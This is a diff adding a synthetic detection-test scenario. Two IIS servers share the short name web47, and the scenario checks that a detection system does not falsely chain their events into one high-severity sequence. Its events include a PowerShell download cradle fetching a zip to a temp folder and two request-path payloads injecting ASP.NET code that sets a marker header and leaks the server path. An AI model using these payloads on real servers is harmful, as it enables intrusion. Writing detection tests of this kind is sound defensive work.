@@ -1,0 +1,36 @@
+# Synthetic scenario (review 9, class 2: host identity). Two servers share the short name web47 in different
+# domains (web47.a.example, web47.b.example). One EDR step (a download cradle) on web47.a.example; two in-process web
+# steps (the marker probe, MapPath) logged by web47.b.example, whose raw IIS log source reports only the short name
+# `web47`. Joined on the full name / a unique inventory mapping, the two hosts never combine: the short `web47` maps to
+# two inventory names (ambiguous -> the web steps do not count) and the AMA table's full name differs. Before the fix
+# Sentinel, LogScale and FortiSIEM truncated both to `web47` (three "steps" across two hosts -> false AIA-SEQ High).
+id: atk47_short_name_collision_medium
+kind: attack
+title: web47.a.example EDR download + web47.b.example in-process marker and MapPath - two hosts, no AIA-SEQ
+provenance:
+  - 'review 9 (LogScale and Sentinel / Defender reports): short-name host join'
+seed: 4747
+domain: corp.example.org
+default_host: web47a
+assets:
+  - {host: web47a, fqdn: web47.a.example, ip: 192.0.2.147, site: app47a.example.org, class: C, role: iis, os: WindowsServer2019}
+  - {host: web47b, fqdn: web47.b.example, iis_source: web47, ip: 192.0.2.148, site: app47b.example.org, class: C, role: iis, os: WindowsServer2019}
+actors:
+  agent: 203.0.113.147
+events:
+  - {t: 0, host: web47a, type: process_create, image: cmd.exe, parent_image: w3wp.exe, cmdline: 'cmd.exe /c powershell -nop -c iwr https://files.example.net/a47.zip -OutFile C:\Windows\Temp\a47.zip', ms_noise: false, step: DOWNLOAD}
+  - {t: 30, host: web47b, type: web_request, src: agent, method: GET, uri: '/:”,1) #If P=0 End Sub Shared Sub New HttpContext.Current.Response.Headers(“X-Marker”)=“NEMESIIS-END” End Sub Sub R(__ctrl) #EndIf /.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_x/default.aspx/', query: x, status: 200, ua: 'NemesIIS-Killworld-G1', bytes: 394, ms_noise: false, step: VERIFY}
+  - {t: 60, host: web47b, type: web_request, src: agent, method: GET, uri: '/:”,1) #If P=0 End Sub Shared Sub New HttpContext.Current.Response.Write(HttpContext.Current.Server.MapPath(“~”)) End Sub Sub R(__ctrl) #EndIf /.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_x/default.aspx/', query: x, status: 200, ua: 'NemesIIS-Killworld-G1', bytes: 412, ms_noise: false, step: RECON}
+expected:
+  aia:
+    - {id: AIA-02, confidence: Medium, via: [edr]}
+  not_expected: [AIA-SEQ, AIA-03]
+  forbid_actions: [isolate, quarantine]
+  top_confidence: High
+  target_class: C
+  response:
+    A: 'auto: block IP (no expiry, human release), kill process, quarantine file; page now; isolation human-approved (<15 min)'
+    B: 'auto: block IP, kill process tree, quarantine file, recycle app pool; isolation one-click'
+    C: 'auto-isolate + block IP + collect investigation package'
+    D: 'auto-isolate + block IP'
+    E: 'auto-isolate'
